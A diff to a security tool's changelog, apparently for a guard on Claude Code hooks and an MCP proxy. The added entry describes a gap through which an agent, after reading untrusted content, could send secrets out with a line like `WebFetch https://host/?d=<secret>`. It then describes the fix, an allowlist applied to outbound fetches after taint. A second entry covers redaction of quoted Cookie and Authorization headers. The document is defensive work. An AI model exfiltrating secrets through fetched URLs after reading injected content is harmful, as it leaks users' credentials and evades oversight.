@@ -28,6 +28,13 @@ The section of a version is used as the release notes of its GitHub release.
 
 ### Fixed
 
+- Claude Code hooks and MCP proxy: after untrusted content, an agent could send data out with
+  `WebFetch https://host/?d=<secret>` in enforce mode, and the trace showed only AT-001. `WebFetch`
+  was neither privileged nor outbound. It is now in a new tool class, `outbound_after_taint`
+  (`[policy]`, default `["WebFetch"]`): before any lower-trust content it fetches freely; after
+  it, a URL whose host is not on the allowlist is denied (asked in ask mode), and AT-002/AT-006
+  report the request. Rule versions: AT-002 5, AT-006 4. The evidence report lists the new
+  policy additions.
 - Redaction: `Cookie` and `Authorization` values written with a quoted header name, as in code
   (`headers={"Cookie": "sid=…", "Authorization": "<key>"}`) or JSON, were stored and exported in
   clear text; the `cookie` and `auth_header` patterns only matched `Cookie:` without quotes. These
